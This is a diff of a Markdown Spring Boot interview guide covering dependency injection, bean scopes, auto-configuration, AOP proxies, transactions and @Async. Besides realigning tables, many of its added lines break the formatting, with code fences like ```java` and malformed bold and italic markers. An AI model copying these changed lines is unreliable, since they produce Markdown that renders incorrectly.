@@ -707,7 +715,7 @@ public GodOrderService(OrderRepository r, PaymentClient p, InventoryService i,
 ```
 
 **Problem 3: Unit Testing Requires Reflection or Spring Context**
-```java
+```java`
 // ❌ Testing field-injected class without Spring:
 class OrderServiceTest {
     @Test
@@ -741,7 +749,7 @@ class OrderServiceTest {
 ```
 
 **The Lombok Solution (Eliminates ALL Boilerplate):**
-```java
+```java`
 // ✅ PRODUCTION STANDARD — Zero boilerplate, full constructor injection
 @Service
 @RequiredArgsConstructor  // Lombok generates: public OrderService(final OrderRepository, final PaymentClient)
@@ -764,16 +772,16 @@ public class OrderService {
 // }
 ```
 
-*Code Walkthrough:*
+* Code Walkthrough:*
 1. **`Objects.requireNonNull()`** — Fails immediately at construction time if Spring fails to wire a dependency, not at request time when a `NullPointerException` would be cryptic.
 2. **`@RequiredArgsConstructor`** — Lombok's compile-time AST transformation. Processes `final` fields and non-`null` annotated fields. Generates a standard Java constructor — no reflection, no runtime overhead. The generated `.class` file contains a normal constructor.
 3. **`@Slf4j`** — Generates `private static final Logger log = LoggerFactory.getLogger(OrderService.class)`. Eliminates logger boilerplate from every class.
 
-| Injection Style | Fields Final | Testable w/o Spring | Detects Bloat | Reflection Used | Spring Recommended |
-|---|---|---|---|---|---|
-| Field (`@Autowired`) | ❌ No | ❌ No (null) | ❌ No | ✅ Yes (risky) | ❌ Deprecated guidance |
-| Setter | ❌ No | ✅ Yes | ❌ No | ❌ No | ⚠️ Optional deps only |
-| Constructor | ✅ Yes (`final`) | ✅ Yes | ✅ Yes (large ctor) | ❌ No | ✅ Always |
+| Injection Style      | Fields Final    | Testable w/o Spring | Detects Bloat      | Reflection Used | Spring Recommended    |
+| -------------------- | --------------- | ------------------- | ------------------ | --------------- | --------------------- |
+| Field (`@Autowired`) | ❌ No            | ❌ No (null)         | ❌ No               | ✅ Yes (risky)   | ❌ Deprecated guidance |
+| Setter               | ❌ No            | ✅ Yes               | ❌ No               | ❌ No            | ⚠️ Optional deps only |
+| Constructor          | ✅ Yes (`final`) | ✅ Yes               | ✅ Yes (large ctor) | ❌ No            | ✅ Always              |
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "If constructor injection is always preferred, why does IntelliJ IDEA still offer 'Generate → Autowired field injection' as an IDE shortcut?"
@@ -794,7 +802,7 @@ Your e‑commerce checkout service uses a `@Service` (singleton) that depends on
 ##### 3. Standout Technical Answer
 
 **Why the Bug Occurs — JVM Object Level:**
-```java
+```java`
 @Service  // Singleton: ONE instance created at startup, lives until JVM shutdown
 public class CheckoutService {
     private final ShoppingCart cart;
@@ -826,7 +834,7 @@ public class ShoppingCart {
 ```
 
 **Fix 1: `ObjectProvider<T>` — Recommended for Production**
-```java
+```java`
 @Service
 public class CheckoutService {
     // ObjectProvider is a Spring factory — does NOT eagerly create the bean
@@ -848,7 +856,7 @@ public class CheckoutService {
 ```
 
 **Fix 2: Scoped CGLIB Proxy**
-```java
+```java`
 @Component
 @Scope(value = "prototype", proxyMode = ScopedProxyMode.TARGET_CLASS)
 public class ShoppingCart {
@@ -878,7 +886,7 @@ public class CheckoutService {
 ```
 
 **Fix 3: `@Lookup` Method Injection (Spring AOP Overrides Method)**
-```java
+```java`
 @Service
 public abstract class CheckoutService {  // MUST be abstract (or @Lookup on concrete class)
 
@@ -892,23 +900,23 @@ public abstract class CheckoutService {  // MUST be abstract (or @Lookup on conc
 }
 ```
 
-| Scope | Instance Count | Spring Manages Lifecycle | @PreDestroy Called |
-|---|---|---|---|
-| `singleton` (default) | 1 per ApplicationContext | ✅ Full | ✅ Yes (on shutdown) |
-| `prototype` | 1 per injection/getBean() | ⚠️ Creation only | ❌ Never |
-| `request` | 1 per HTTP request | ✅ Full | ✅ Yes (request end) |
-| `session` | 1 per HTTP session | ✅ Full | ✅ Yes (session expire) |
-| `application` | 1 per ServletContext | ✅ Full | ✅ Yes |
+| Scope                 | Instance Count            | Spring Manages Lifecycle | @PreDestroy Called     |
+| --------------------- | ------------------------- | ------------------------ | ---------------------- |
+| `singleton` (default) | 1 per ApplicationContext  | ✅ Full                   | ✅ Yes (on shutdown)    |
+| `prototype`           | 1 per injection/getBean() | ⚠️ Creation only         | ❌ Never                |
+| `request`             | 1 per HTTP request        | ✅ Full                   | ✅ Yes (request end)    |
+| `session`             | 1 per HTTP session        | ✅ Full                   | ✅ Yes (session expire) |
+| `application`         | 1 per ServletContext      | ✅ Full                   | ✅ Yes                  |
 
-| Fix | Mechanism | Pros | Cons |
-|---|---|---|---|
-| `ObjectProvider<T>` | Lazy factory, explicit `getObject()` | Clear intent, no proxy overhead | Must call `getObject()` explicitly |
-| `ScopedProxyMode.TARGET_CLASS` | CGLIB proxy wraps bean | Transparent to caller | Proxy overhead, CGLIB subclass needed |
-| `@Lookup` | Spring overrides method bytecode | Clean API | Class must be overridable (no `final`) |
+| Fix                            | Mechanism                            | Pros                            | Cons                                   |
+| ------------------------------ | ------------------------------------ | ------------------------------- | -------------------------------------- |
+| `ObjectProvider<T>`            | Lazy factory, explicit `getObject()` | Clear intent, no proxy overhead | Must call `getObject()` explicitly     |
+| `ScopedProxyMode.TARGET_CLASS` | CGLIB proxy wraps bean               | Transparent to caller           | Proxy overhead, CGLIB subclass needed  |
+| `@Lookup`                      | Spring overrides method bytecode     | Clean API                       | Class must be overridable (no `final`) |
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "Does Spring call `@PreDestroy` on prototype-scoped beans?"
-- **Winning Answer**: "No. Spring does **not** manage the full lifecycle of prototype beans. After creating and injecting the instance, Spring relinquishes all control. `@PreDestroy`, `DisposableBean.destroy()`, and `destroyMethod` are **never** called by Spring for prototype beans. The bean is garbage-collected when no longer referenced by your code. If cleanup logic is needed, implement `DisposableBean` in the prototype class and invoke `destroy()` manually, or use a custom `DestructionAwareBeanPostProcessor` that tracks created prototypes and destroys them when the singleton that owns them is destroyed."
+- **Winning Answer**: "No. Spring does **not**manage the full lifecycle of prototype beans. After creating and injecting the instance, Spring relinquishes all control. `@PreDestroy`, `DisposableBean.destroy()`, and `destroyMethod` are**never** called by Spring for prototype beans. The bean is garbage-collected when no longer referenced by your code. If cleanup logic is needed, implement `DisposableBean` in the prototype class and invoke `destroy()` manually, or use a custom `DestructionAwareBeanPostProcessor` that tracks created prototypes and destroys them when the singleton that owns them is destroyed."
 
 ---
 
@@ -926,20 +934,20 @@ You add `spring-boot-starter-data-jpa` to `pom.xml`, and without writing a singl
 ##### 3. Standout Technical Answer
 
 **The Complete Auto-Configuration Pipeline:**
-| Pipeline Stage | Framework Engine & Class | Operational Mechanism | Verification & Evaluation Rule | Registry State & Output |
-| :--- | :--- | :--- | :--- | :--- |
-| **1. Annotation Trigger** | `@EnableAutoConfiguration` | Bundled inside `@SpringBootApplication`; imports `AutoConfigurationImportSelector.class`. | Triggers during configuration class scanning | Initiates auto-config resolution |
-| **2. Import Manifest Loading** | `AutoConfigurationImportSelector` | Scans classpath for `META-INF/spring/org.springframework.boot.autoconfigure.AutoConfiguration.imports`. | Loads ~150 core auto-configuration classes into memory | List of candidate classes |
-| **3. Conditional Filtering** | `OnClassCondition`, `OnBeanCondition` | Evaluates `@ConditionalOnClass`, `@ConditionalOnMissingBean`, `@ConditionalOnProperty` annotations. | E.g. `DataSource.class` is on classpath AND no user-defined `DataSource` bean exists | Candidate retained for registration |
-| **4. Configuration Binding** | `ConfigurationPropertiesBindingPostProcessor` | Binds external configuration properties (`spring.datasource.*`) to `DataSourceProperties` POJO. | Validates property syntax, data types, and required fields | Configured properties instance |
-| **5. Singleton Creation** | `DataSourceConfiguration.Hikari` | Instantiates `HikariDataSource` configured with resolved properties (pool size, URL, credentials). | Standard bean creation lifecycle execution | Stored in `singletonObjects["dataSource"]` |
+| Pipeline Stage                 | Framework Engine & Class                      | Operational Mechanism                                                                                   | Verification & Evaluation Rule                                                       | Registry State & Output                    |
+| :----------------------------- | :-------------------------------------------- | :------------------------------------------------------------------------------------------------------ | :----------------------------------------------------------------------------------- | :----------------------------------------- |
+| **1. Annotation Trigger**      | `@EnableAutoConfiguration`                    | Bundled inside `@SpringBootApplication`; imports `AutoConfigurationImportSelector.class`.               | Triggers during configuration class scanning                                         | Initiates auto-config resolution           |
+| **2. Import Manifest Loading** | `AutoConfigurationImportSelector`             | Scans classpath for `META-INF/spring/org.springframework.boot.autoconfigure.AutoConfiguration.imports`. | Loads ~150 core auto-configuration classes into memory                               | List of candidate classes                  |
+| **3. Conditional Filtering**   | `OnClassCondition`, `OnBeanCondition`         | Evaluates `@ConditionalOnClass`, `@ConditionalOnMissingBean`, `@ConditionalOnProperty` annotations.     | E.g. `DataSource.class` is on classpath AND no user-defined `DataSource` bean exists | Candidate retained for registration        |
+| **4. Configuration Binding**   | `ConfigurationPropertiesBindingPostProcessor` | Binds external configuration properties (`spring.datasource.*`) to `DataSourceProperties` POJO.         | Validates property syntax, data types, and required fields                           | Configured properties instance             |
+| **5. Singleton Creation**      | `DataSourceConfiguration.Hikari`              | Instantiates `HikariDataSource` configured with resolved properties (pool size, URL, credentials).      | Standard bean creation lifecycle execution                                           | Stored in `singletonObjects["dataSource"]` |
 
 > [!NOTE]
 > **Auto-Configuration Execution Flow:**
 > `@SpringBootApplication` ──► `@EnableAutoConfiguration` ──► `AutoConfigurationImportSelector` ──► `Read AutoConfiguration.imports` ──► `Evaluate @Conditional* Annotations` ──► `Bind @ConfigurationProperties` ──► `Register & Instantiate Beans`
 
 **The Auto-Configuration Source Code (Simplified):**
-```java
+```java`
 // DataSourceAutoConfiguration.java (inside spring-boot-autoconfigure JAR)
 @AutoConfiguration(before = SqlInitializationAutoConfiguration.class)
 @ConditionalOnClass({ DataSource.class, EmbeddedDatabaseType.class })
@@ -967,7 +975,7 @@ public class DataSourceAutoConfiguration {
 ```
 
 **Debugging Auto-Configuration Decisions:**
-```bash
+```bash`
 # Option 1: Start app with --debug flag
 java -jar myapp.jar --debug
 # Output shows:
@@ -989,7 +997,7 @@ private ConditionEvaluationReport report;
 ```
 
 **Overriding Auto-Configuration:**
-```java
+```java`
 // Override HikariCP with a custom DataSource (e.g., for multi-tenancy)
 @Configuration
 public class CustomDataSourceConfig {
@@ -1006,7 +1014,7 @@ public class CustomDataSourceConfig {
 }
 ```
 
-```java
+```java`
 // Exclude specific auto-configurations entirely
 @SpringBootApplication(exclude = {
     DataSourceAutoConfiguration.class,    // No DB auto-config
@@ -1016,15 +1024,15 @@ public class CustomDataSourceConfig {
 public class MyApp { }
 ```
 
-| Conditional Annotation | Evaluated Against | Example Use |
-|---|---|---|
-| `@ConditionalOnClass` | Classpath (class loading) | Activates if `DataSource.class` present |
-| `@ConditionalOnMissingBean` | ApplicationContext bean registry | Back off if user defined own bean |
-| `@ConditionalOnProperty` | Environment properties | `spring.cache.type=redis` → configure Redis |
-| `@ConditionalOnWebApplication` | WebApplicationContext type | Only for servlet/reactive web apps |
-| `@ConditionalOnMissingClass` | Classpath (class NOT present) | Fallback when optional lib absent |
-| `@ConditionalOnResource` | Classpath resources | Config file present |
-| `@ConditionalOnExpression` | SpEL expression | Complex conditional logic |
+| Conditional Annotation         | Evaluated Against                | Example Use                                 |
+| ------------------------------ | -------------------------------- | ------------------------------------------- |
+| `@ConditionalOnClass`          | Classpath (class loading)        | Activates if `DataSource.class` present     |
+| `@ConditionalOnMissingBean`    | ApplicationContext bean registry | Back off if user defined own bean           |
+| `@ConditionalOnProperty`       | Environment properties           | `spring.cache.type=redis` → configure Redis |
+| `@ConditionalOnWebApplication` | WebApplicationContext type       | Only for servlet/reactive web apps          |
+| `@ConditionalOnMissingClass`   | Classpath (class NOT present)    | Fallback when optional lib absent           |
+| `@ConditionalOnResource`       | Classpath resources              | Config file present                         |
+| `@ConditionalOnExpression`     | SpEL expression                  | Complex conditional logic                   |
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "If two auto-configuration classes both define a `DataSource` bean with `@ConditionalOnMissingBean`, and they're loaded simultaneously — does the JVM's class loading order determine which one wins?"
@@ -1045,7 +1053,7 @@ You define two `@Bean` methods in a `@Configuration` class. The `jdbcTemplate()`
 ##### 3. Standout Technical Answer
 
 **Full Mode (Default — `proxyBeanMethods = true`):**
-```java
+```java`
 @Configuration  // Spring generates a CGLIB subclass of this class at startup
 public class AppConfig {
 
@@ -1073,7 +1081,7 @@ public class AppConfig {
 ```
 
 **The CGLIB Subclass Spring Generates (Conceptual):**
-```java
+```java`
 // Spring generates this class at runtime using CGLIB (ByteBuddy in Spring 6)
 // The actual generated class name: AppConfig$$SpringCGLIB$$0
 public class AppConfig$$SpringCGLIB$$0 extends AppConfig {
@@ -1104,7 +1112,7 @@ public class AppConfig$$SpringCGLIB$$0 extends AppConfig {
 ```
 
 **Lite Mode (`proxyBeanMethods = false`) — For GraalVM and Faster Startup:**
-```java
+```java`
 @Configuration(proxyBeanMethods = false)  // No CGLIB subclass generated!
 public class AppConfig {
 
@@ -1138,15 +1146,15 @@ public JdbcTemplate jdbcTemplateBUGGY() {
 }
 ```
 
-*Code Walkthrough:*
+* Code Walkthrough:*
 1. **Full Mode**: Every `@Bean` method call within the same `@Configuration` class is intercepted by the CGLIB proxy. The proxy checks the `singletonObjects` cache before calling the real method. Safe for inter-bean dependencies via method calls.
 2. **Lite Mode**: No proxy generated. `@Bean` methods are plain factory methods. Direct inter-bean method calls create new instances (not singletons). Use parameter injection instead.
 3. **Spring Boot 3 uses Lite Mode extensively** — all 150+ auto-configuration classes use `@AutoConfiguration` which implies `@Configuration(proxyBeanMethods = false)` for faster startup and GraalVM compatibility.
 
-| Mode | CGLIB Generated | Inter-Bean Calls Safe | Startup Speed | GraalVM Native |
-|---|---|---|---|---|
-| Full (`true`, default) | ✅ Yes | ✅ Yes (proxy intercepts) | Slower (~5ms/config class) | ⚠️ Needs AOT processing |
-| Lite (`false`) | ❌ No | ❌ No (new instance!) | Faster | ✅ Yes |
+| Mode                   | CGLIB Generated | Inter-Bean Calls Safe    | Startup Speed              | GraalVM Native          |
+| ---------------------- | --------------- | ------------------------ | -------------------------- | ----------------------- |
+| Full (`true`, default) | ✅ Yes           | ✅ Yes (proxy intercepts) | Slower (~5ms/config class) | ⚠️ Needs AOT processing |
+| Lite (`false`)         | ❌ No            | ❌ No (new instance!)     | Faster                     | ✅ Yes                   |
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "What happens at runtime if I call a `@Bean` method from within a `@Configuration(proxyBeanMethods = false)` class? Will Spring throw an exception?"
@@ -1166,7 +1174,7 @@ You need to execute custom initialization logic after all dependencies are injec
 
 ##### 3. Standout Technical Answer
 
-```java
+```java`
 @Service
 @Slf4j
 public class PricingCacheService implements InitializingBean, DisposableBean,
@@ -1256,7 +1264,7 @@ public class PricingCacheService implements InitializingBean, DisposableBean,
 ```
 
 **Critical: `@PostConstruct` Runs on Raw Bean (Before AOP Proxy):**
-```java
+```java`
 @Service
 public class OrderService {
 
@@ -1288,14 +1296,14 @@ public class DataInitializer implements ApplicationRunner {
 }
 ```
 
-| Callback | Fires At | On Raw/Proxy Bean | Spring API Coupling | Recommended |
-|---|---|---|---|---|
-| `@PostConstruct` | Step 6 | Raw (no proxy yet) | No (JSR-250) | ✅ Yes (for simple init) |
-| `InitializingBean.afterPropertiesSet()` | Step 7 | Raw | Yes (Spring) | ⚠️ When ordering after @PostConstruct matters |
-| `@Bean(initMethod = "init")` | Step 8 | Raw | No (declaration) | ✅ For third-party beans |
-| `ApplicationRunner.run()` | After all Step 9s | Proxy | No (Spring Boot) | ✅ When @Transactional init needed |
-| `@PreDestroy` | Step 11 | Proxy | No (JSR-250) | ✅ Yes |
-| `DisposableBean.destroy()` | Step 12 | Proxy | Yes (Spring) | ⚠️ Rarely needed |
+| Callback                                | Fires At          | On Raw/Proxy Bean  | Spring API Coupling | Recommended                                   |
+| --------------------------------------- | ----------------- | ------------------ | ------------------- | --------------------------------------------- |
+| `@PostConstruct`                        | Step 6            | Raw (no proxy yet) | No (JSR-250)        | ✅ Yes (for simple init)                       |
+| `InitializingBean.afterPropertiesSet()` | Step 7            | Raw                | Yes (Spring)        | ⚠️ When ordering after @PostConstruct matters |
+| `@Bean(initMethod = "init")`            | Step 8            | Raw                | No (declaration)    | ✅ For third-party beans                       |
+| `ApplicationRunner.run()`               | After all Step 9s | Proxy              | No (Spring Boot)    | ✅ When @Transactional init needed             |
+| `@PreDestroy`                           | Step 11           | Proxy              | No (JSR-250)        | ✅ Yes                                         |
+| `DisposableBean.destroy()`              | Step 12           | Proxy              | Yes (Spring)        | ⚠️ Rarely needed                              |
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "During graceful shutdown, in what order are beans destroyed? Is it the reverse of initialization order?"
@@ -1316,7 +1324,7 @@ A critical payment processing bug reaches production: a `@Transactional` method 
 ##### 3. Standout Technical Answer
 
 **The Bug in Production:**
-```java
+```java`
 @Service
 public class PaymentService {
 
@@ -1350,10 +1358,10 @@ public class PaymentService {
 ```
 
 **Proxy Architecture Visualization:**
-| Call Type | Ingress Path | Interception Mechanics | Transaction / AOP Context | Production Result & Risk |
-| :--- | :--- | :--- | :--- | :--- |
-| **External Call (via REST Controller)** | Controller ──► `PaymentService$$SpringCGLIB$$0` ──► `PaymentService` | CGLIB proxy intercepts method call; borrows DB connection from HikariCP, disables auto-commit, binds connection to `TransactionSynchronizationManager` (ThreadLocal). | **Active Transaction Boundary** | Method executes inside managed transaction; commits or rolls back cleanly on exception. |
-| **Self-Invocation (Internal `this` call)** | `processPayment()` ──► `this.chargeAndAlert()` | Calls method directly on the internal raw JVM instance (`this`); **CGLIB proxy is completely bypassed**! | **NO Transaction / Interception** | `chargeAndAlert()` executes without transaction context; DB updates fail silently or lack rollback protection. |
+| Call Type                                  | Ingress Path                                                         | Interception Mechanics                                                                                                                                                | Transaction / AOP Context         | Production Result & Risk                                                                                       |
+| :----------------------------------------- | :------------------------------------------------------------------- | :-------------------------------------------------------------------------------------------------------------------------------------------------------------------- | :-------------------------------- | :------------------------------------------------------------------------------------------------------------- |
+| **External Call (via REST Controller)**| Controller ──► `PaymentService$$SpringCGLIB$$0` ──► `PaymentService` | CGLIB proxy intercepts method call; borrows DB connection from HikariCP, disables auto-commit, binds connection to `TransactionSynchronizationManager` (ThreadLocal). |**Active Transaction Boundary**   | Method executes inside managed transaction; commits or rolls back cleanly on exception.                        |
+| **Self-Invocation (Internal `this` call)**| `processPayment()` ──► `this.chargeAndAlert()`                       | Calls method directly on the internal raw JVM instance (`this`);**CGLIB proxy is completely bypassed**!                                                               |**NO Transaction / Interception** | `chargeAndAlert()` executes without transaction context; DB updates fail silently or lack rollback protection. |
 
 > [!WARNING]
 > **Proxy Call vs Self-Invocation Flow:**
@@ -1361,7 +1369,7 @@ public class PaymentService {
 > - **Self-Invocation:** `Caller` ──► `[CGLIB Proxy]` ──► `Raw.processPayment()` ──► `this.chargeAndAlert()` *(Bypasses Proxy! Zero Transaction!)*
 
 **Fix 1: Extract to a Separate Bean (✅ Recommended)**
-```java
+```java`
 @Service
 public class PaymentService {
     private final PaymentTransactionService txnService;  // INJECTED AS PROXY
@@ -1391,7 +1399,7 @@ public class PaymentTransactionService {
 ```
 
 **Fix 2: Self-Injection via `@Lazy` (Quick Fix)**
-```java
+```java`
 @Service
 public class PaymentService {
 
@@ -1414,7 +1422,7 @@ public class PaymentService {
 ```
 
 **Fix 3: `AopContext.currentProxy()` (Last Resort — Fragile)**
-```java
+```java`
 // Requires: @EnableAspectJAutoProxy(exposeProxy = true)
 @Service
 public class PaymentService {
@@ -1431,24 +1439,24 @@ public class PaymentService {
 ```
 
 **The Self-Invocation Problem Applies to ALL Spring AOP Annotations:**
-| Annotation | Normal External Call Behavior | Internal Self-Invocation Consequence | Production Failure Severity |
-| :--- | :--- | :--- | :--- |
-| **`@Transactional`** | Wraps in DB transaction; handles commit/rollback | Executes in autocommit mode; zero rollback protection | **P1 Data Corruption** (Partial DB writes persisted) |
-| **`@Cacheable`** | Inspects cache; returns cached result on hit | Always executes method; cache is never read or populated | **P2 Performance Degrade** (Database slammed by duplicate queries) |
-| **`@Async`** | Dispatches task to background `ThreadPoolTaskExecutor` | Executes synchronously on HTTP worker thread | **P1 Latency Explosion** (Tomcat thread pool exhausted) |
-| **`@Retryable`** | Retries method execution on configured exceptions | Exception propagates immediately without retry | **P2 Reliability Loss** (Transient network blips fail requests) |
-| **`@PreAuthorize`** | Evaluates SpEL security expression; blocks unauthorized calls | **Security check bypassed entirely!** | **P0 Security Vulnerability** (Unauthorized privilege escalation) |
+| Annotation           | Normal External Call Behavior                                 | Internal Self-Invocation Consequence                     | Production Failure Severity                                        |
+| :------------------- | :------------------------------------------------------------ | :------------------------------------------------------- | :----------------------------------------------------------------- |
+| **`@Transactional`**| Wraps in DB transaction; handles commit/rollback              | Executes in autocommit mode; zero rollback protection    |**P1 Data Corruption** (Partial DB writes persisted)               |
+| **`@Cacheable`**| Inspects cache; returns cached result on hit                  | Always executes method; cache is never read or populated |**P2 Performance Degrade** (Database slammed by duplicate queries) |
+| **`@Async`**| Dispatches task to background `ThreadPoolTaskExecutor`        | Executes synchronously on HTTP worker thread             |**P1 Latency Explosion** (Tomcat thread pool exhausted)            |
+| **`@Retryable`**| Retries method execution on configured exceptions             | Exception propagates immediately without retry           |**P2 Reliability Loss** (Transient network blips fail requests)    |
+| **`@PreAuthorize`**| Evaluates SpEL security expression; blocks unauthorized calls |**Security check bypassed entirely!**|**P0 Security Vulnerability** (Unauthorized privilege escalation)  |
 
-| Fix | Mechanism | Code Change | Risk |
-|---|---|---|---|
-| Extract to separate bean | External call via DI proxy | Add new class | Clean, testable, zero risk |
-| Self-injection (`@Lazy`) | Inject proxy reference into self | 2 lines | Circular dep if no @Lazy |
-| `AopContext.currentProxy()` | ThreadLocal proxy access | 1 line + @EnableAspectJAutoProxy | Fragile, hidden coupling |
-| AspectJ compile-time weaving | Bytecode weaving, no proxy | Requires AspectJ plugin | Handles self-invocation, complex setup |
+| Fix                          | Mechanism                        | Code Change                      | Risk                                   |
+| ---------------------------- | -------------------------------- | -------------------------------- | -------------------------------------- |
+| Extract to separate bean     | External call via DI proxy       | Add new class                    | Clean, testable, zero risk             |
+| Self-injection (`@Lazy`)     | Inject proxy reference into self | 2 lines                          | Circular dep if no @Lazy               |
+| `AopContext.currentProxy()`  | ThreadLocal proxy access         | 1 line + @EnableAspectJAutoProxy | Fragile, hidden coupling               |
+| AspectJ compile-time weaving | Bytecode weaving, no proxy       | Requires AspectJ plugin          | Handles self-invocation, complex setup |
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "You extract `chargeAndAlert()` to a separate `PaymentTransactionService` and annotate it with `@Transactional`. But the outer `processPayment()` in `PaymentService` is also `@Transactional`. What transaction does `chargeAndAlert()` join, and what happens if it throws?"
-- **Winning Answer**: "With default propagation `REQUIRED`, `chargeAndAlert()` **joins the existing transaction** started by `processPayment()`. There is only ONE transaction, ONE database connection, and ONE commit/rollback for the entire chain. If `fraudAlertService.raiseAlert()` inside `chargeAndAlert()` throws a `RuntimeException`, the entire transaction — including `accountRepo.debit()` from `processPayment()` — is marked for rollback. This is the correct atomic behavior: either the full payment operation succeeds (debit + charge + alert) or the entire operation rolls back. To achieve different transactional semantics (e.g., commit the debit regardless of alert failure), use `REQUIRES_NEW` propagation on `chargeAndAlert()` — but be aware this requires a **second database connection** from HikariCP."
+- **Winning Answer**: "With default propagation `REQUIRED`, `chargeAndAlert()` **joins the existing transaction**started by `processPayment()`. There is only ONE transaction, ONE database connection, and ONE commit/rollback for the entire chain. If `fraudAlertService.raiseAlert()` inside `chargeAndAlert()` throws a `RuntimeException`, the entire transaction — including `accountRepo.debit()` from `processPayment()` — is marked for rollback. This is the correct atomic behavior: either the full payment operation succeeds (debit + charge + alert) or the entire operation rolls back. To achieve different transactional semantics (e.g., commit the debit regardless of alert failure), use `REQUIRES_NEW` propagation on `chargeAndAlert()` — but be aware this requires a**second database connection** from HikariCP."
 
 ---
 
@@ -1466,7 +1474,7 @@ Your payment processing system has a main `@Transactional` method that saves an 
 
 **All 7 Transaction Propagation Types:**
 
-```java
+```java`
 // SCENARIO: OrderFacade calls OrderService (REQUIRED), AuditService (REQUIRES_NEW),
 //           InventoryService (NESTED)
 @Service
@@ -1528,7 +1536,7 @@ public class InventoryService {
 
 **All 7 Propagation Types — Database-Level Mechanics:**
 
-```java
+```java`
 // 1. REQUIRED (default) — Join existing or create new transaction
 @Transactional(propagation = Propagation.REQUIRED)
 // If T1 exists: runs inside T1, same connection, same commit/rollback
@@ -1577,15 +1585,15 @@ public class InventoryService {
 // Use: Validation that no transaction is accidentally active (rare)
 ```
 
-| Propagation | Existing Tx | No Existing Tx | Connections Used | DB Mechanism |
-|---|---|---|---|---|
-| `REQUIRED` | Joins existing | Creates new | 1 | `BEGIN` if new |
-| `REQUIRES_NEW` | Suspends, creates new | Creates new | 2 | `BEGIN` on new conn |
-| `NESTED` | Creates savepoint | Creates new | 1 | `SAVEPOINT sp1` |
-| `SUPPORTS` | Joins existing | None | 0 or 1 | None if no outer |
-| `NOT_SUPPORTED` | Suspends existing | None | 0 | None |
-| `MANDATORY` | Joins existing | Exception | 1 | N/A |
-| `NEVER` | Exception | None | 0 | None |
+| Propagation     | Existing Tx           | No Existing Tx | Connections Used | DB Mechanism        |
+| --------------- | --------------------- | -------------- | ---------------- | ------------------- |
+| `REQUIRED`      | Joins existing        | Creates new    | 1                | `BEGIN` if new      |
+| `REQUIRES_NEW`  | Suspends, creates new | Creates new    | 2                | `BEGIN` on new conn |
+| `NESTED`        | Creates savepoint     | Creates new    | 1                | `SAVEPOINT sp1`     |
+| `SUPPORTS`      | Joins existing        | None           | 0 or 1           | None if no outer    |
+| `NOT_SUPPORTED` | Suspends existing     | None           | 0                | None                |
+| `MANDATORY`     | Joins existing        | Exception      | 1                | N/A                 |
+| `NEVER`         | Exception             | None           | 0                | None                |
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "If `REQUIRES_NEW` acquires a NEW database connection while T1 still holds its connection, what happens when HikariCP's pool is at maximum capacity?"
@@ -1606,7 +1614,7 @@ Your team has two beans: one implements an interface (`UserService implements IU
 ##### 3. Standout Technical Answer
 
 **JDK Dynamic Proxy — Interface-Based:**
-```java
+```java`
 // JDK Dynamic Proxy is created when:
 // 1. The bean implements at least one interface
 // 2. @EnableAspectJAutoProxy(proxyTargetClass = false) is set (non-default in Spring Boot)
@@ -1644,7 +1652,7 @@ private IUserService userService;  // ✅ Works — proxy implements IUserServic
 ```
 
 **CGLIB Proxy — Subclass-Based:**
-```java
+```java`
 // CGLIB proxy is created when:
 // 1. Bean does NOT implement any interface, OR
 // 2. @EnableAspectJAutoProxy(proxyTargetClass = true) [Spring Boot default!]
@@ -1682,7 +1690,7 @@ private ReportService reportService;  // ✅ Works even with CGLIB proxy
 ```
 
 **Spring Boot Default: CGLIB for Everything**
-```java
+```java`
 // Spring Boot 2.0+ sets proxyTargetClass = true by default in:
 // @EnableAspectJAutoProxy(proxyTargetClass = true)
 // This means CGLIB is used for ALL beans — even those with interfaces
@@ -1698,7 +1706,7 @@ public class Application { }
 ```
 
 **Forcing JDK Proxy (Rare — Security or Performance Reason):**
-```java
+```java`
 // Revert to JDK proxy for interface-implementing beans:
 @Configuration
 @EnableAspectJAutoProxy(proxyTargetClass = false)  // JDK proxy when possible
@@ -1708,16 +1716,16 @@ public class AopConfig { }
 @Scope(proxyMode = ScopedProxyMode.INTERFACES)  // JDK proxy for this bean's scope proxy
 ```
 
-| Aspect | JDK Dynamic Proxy | CGLIB Subclass |
-|---|---|---|
-| Requires interface | ✅ Yes | ❌ No |
-| Handles concrete classes | ❌ No | ✅ Yes |
-| `final` class support | N/A | ❌ Cannot subclass |
-| `final` method support | N/A | ❌ Cannot override |
-| Proxy creation speed | Faster | Slightly slower |
-| Method invocation speed | Slightly slower (reflection) | Faster (bytecode) |
-| Spring Boot default | No | ✅ Yes (proxyTargetClass=true) |
-| GraalVM native | ⚠️ Needs reflection config | ⚠️ Needs AOT subclass gen |
+| Aspect                   | JDK Dynamic Proxy            | CGLIB Subclass                |
+| ------------------------ | ---------------------------- | ----------------------------- |
+| Requires interface       | ✅ Yes                        | ❌ No                          |
+| Handles concrete classes | ❌ No                         | ✅ Yes                         |
+| `final` class support    | N/A                          | ❌ Cannot subclass             |
+| `final` method support   | N/A                          | ❌ Cannot override             |
+| Proxy creation speed     | Faster                       | Slightly slower               |
+| Method invocation speed  | Slightly slower (reflection) | Faster (bytecode)             |
+| Spring Boot default      | No                           | ✅ Yes (proxyTargetClass=true) |
+| GraalVM native           | ⚠️ Needs reflection config   | ⚠️ Needs AOT subclass gen     |
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "You have a `@Service` class marked as `final` class. Will Spring's `@Transactional` work on it?"
@@ -1737,7 +1745,7 @@ Your notification service sends email, SMS, and push notifications asynchronousl
 
 ##### 3. Standout Technical Answer
 
-```java
+```java`
 @Configuration
 @EnableAsync  // Enables @Async processing — registers AsyncAnnotationBeanPostProcessor
 public class AsyncConfig implements AsyncConfigurer {
@@ -1846,17 +1854,17 @@ public class NotificationService {
 }
 ```
 
-| Workload Classification | Primary Constraint | Recommended Pool Sizing Formula | Queue Capacity Configuration | Engineering Rationale |
-| :--- | :--- | :--- | :--- | :--- |
